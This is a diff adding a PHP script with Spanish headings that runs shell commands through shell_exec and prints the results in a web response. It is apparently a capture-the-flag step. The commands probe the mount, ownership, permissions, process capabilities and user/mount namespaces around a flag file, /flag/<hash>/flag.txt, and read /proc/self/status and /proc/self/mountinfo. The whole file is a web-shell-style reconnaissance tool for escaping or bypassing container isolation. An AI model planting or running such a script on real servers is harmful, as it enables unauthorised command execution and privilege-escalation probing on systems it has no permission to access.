@@ -1,0 +1,35 @@
+
+<?php
+header("Content-Type: text/plain; charset=UTF-8");
+
+$commands = [
+    "=== MONTAJE DE FLAG ===",
+    "findmnt -T /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt -o TARGET,SOURCE,FSTYPE,OPTIONS 2>&1",
+    
+    "=== MOUNTINFO ===",
+    "grep -E ' /flag| /var/www' /proc/self/mountinfo",
+
+    "=== IDENTIDAD Y MAPAS ===",
+    "id",
+    "cat /proc/self/uid_map",
+    "cat /proc/self/gid_map",
+    
+    "=== PERMISOS DEL MONTAJE ===",
+    "stat -c '%A %a %U:%G %u:%g %n' /flag /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4 /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt",
+
+    "=== CAPACIDADES DEL PROCESO PHP ===",
+    "grep -E 'Cap(Inh|Prm|Eff|Bnd|Amb)|NoNewPrivs' /proc/self/status",
+
+    "=== CONFIGURACION DE NAMESPACE ===",
+    "readlink /proc/self/ns/user; readlink /proc/1/ns/user",
+    "readlink /proc/self/ns/mnt; readlink /proc/1/ns/mnt"
+];
+
+foreach ($commands as $cmd) {
+    if (strpos($cmd, "===") === 0) {
+        echo "\n$cmd\n";
+    } else {
+        echo shell_exec($cmd . " 2>&1") . "\n";
+    }
+}
+?>
